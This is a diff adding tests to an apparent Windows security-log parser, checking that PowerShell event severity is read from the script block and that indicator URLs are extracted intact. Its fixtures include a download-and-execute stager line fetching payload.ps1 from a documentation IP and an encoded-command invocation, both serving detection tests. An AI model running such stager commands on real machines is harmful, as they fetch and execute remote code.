@@ -127,6 +127,34 @@ console.log("\n=== WIN-P2: PowerShell 4104 reads the principal from the <System>
   ok(!!r && !/^\?*$/.test(String(r.user ?? "?")), "a genuine 4104 is no longer attributed to nobody");
 }
 
+console.log("\n=== WIN-P4: PowerShell severity comes from the script, not from the capture boundary ===");
+{
+  // The key=value capture runs to end of line whenever a trailing field has a
+  // spaced value — and `HostApplication`, which is IN the boundary list, always
+  // does, because its value is a full command line. `isSuspicious` therefore read
+  // the HOST command line instead of the script, and `-ExecutionPolicy Bypass
+  // -NonInteractive` is the host command line of essentially every scheduled
+  // PowerShell job on Windows. That escalated benign estate-wide telemetry to
+  // `error`. Both directions are pinned: benign must not escalate, and a genuine
+  // stager must still reach `error` with its indicator intact.
+  const lvl: Array<[string, string, string]> = [
+    ["benign block, Bypass in the host tail", `<13>Aug 18 10:00:00 WS07 PowerShell EventID=4104 ScriptBlockText=Get-Service -Name Spooler HostApplication=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\ops\\health.ps1`, "warn"],
+    ["benign 600, Bypass in the host tail", `<13>Aug 18 10:00:00 WS07 PowerShell EventID=600 ScriptBlockText=Get-Date HostApplication=powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\ops\\x.ps1`, "info"],
+    ["benign 4103, Bypass in the host tail", `<13>Aug 18 10:00:00 WS07 PowerShell EventID=4103 ScriptBlockText=Get-ChildItem C:\\temp HostApplication=powershell.exe -NonInteractive -ExecutionPolicy Bypass`, "info"],
+    ["stager past a semicolon still escalates", `<13>Aug 18 10:00:00 WS07 PowerShell EventID=4104 ScriptBlockText=$ErrorActionPreference='SilentlyContinue'; IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1') UserName=CORP\\jdoe`, "error"],
+    ["encoded command still escalates", `<13>Aug 18 10:00:00 WS07 PowerShell EventID=4104 ScriptBlockText=powershell -encodedcommand SQBFAFgA UserName=CORP\\jdoe`, "error"],
+    ["plain block with no tail", `<13>Aug 18 10:00:00 WS07 PowerShell EventID=4104 ScriptBlockText=Get-Process`, "warn"],
+  ];
+  for (const [name, line, want] of lvl) {
+    const r: any = parseLogLine(line);
+    ok(r?.level === want, `${name} -> level ${want} (got ${r?.level})`);
+  }
+  // The indicator must survive the change that fixed the level.
+  const stager: any = parseLogLine(`<13>Aug 18 10:00:00 WS07 PowerShell EventID=4104 ScriptBlockText=$ErrorActionPreference='SilentlyContinue'; IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/payload.ps1') UserName=CORP\\jdoe`);
+  ok(Array.isArray(stager?.iocs) && stager.iocs.includes("url:http://203.0.113.5/payload.ps1"),
+    "the stager's full URL is still extracted, untruncated");
+}
+
 console.log("\n=== WIN-P3: structured Windows selectors are addressable from a rule condition ===");
 if (!process.env.DATABASE_URL) {
   console.log("  ⚠️  DATABASE_URL not set — skipping the rule-engine section.");
